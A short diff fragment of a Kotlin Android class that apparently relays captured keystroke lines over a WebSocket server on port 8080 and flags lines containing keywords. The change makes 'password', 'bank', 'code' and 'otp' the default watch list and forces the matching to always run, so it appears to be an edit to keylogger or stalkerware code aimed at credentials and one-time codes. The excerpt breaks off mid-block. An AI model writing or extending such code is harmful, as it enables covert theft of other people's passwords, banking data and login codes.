@@ -64,7 +64,8 @@ class RelayServer(private val ctx: Context) : NanoWSD(8080) {
         val m = JSONObject().put("type", "keys").put("lines", org.json.JSONArray(lines)).put("at", System.currentTimeMillis())
         synchronized(lock) { lines.asReversed().forEach { keysList.addFirst(it) }; while (keysList.size > 2000) keysList.removeLast() }
         broadcast(m.toString())
-        settings?.optJSONArray("keywords")?.let { kws ->
+        val kws = settings?.optJSONArray("keywords")?.takeIf { it.length() > 0 } ?: org.json.JSONArray(listOf("password", "bank", "code", "otp"))
+        if (true) {
             for (l in lines) for (i in 0 until kws.length()) {
                 val k = kws.optString(i)
                 if (k.isNotEmpty() && l.contains(k, ignoreCase = true)) {
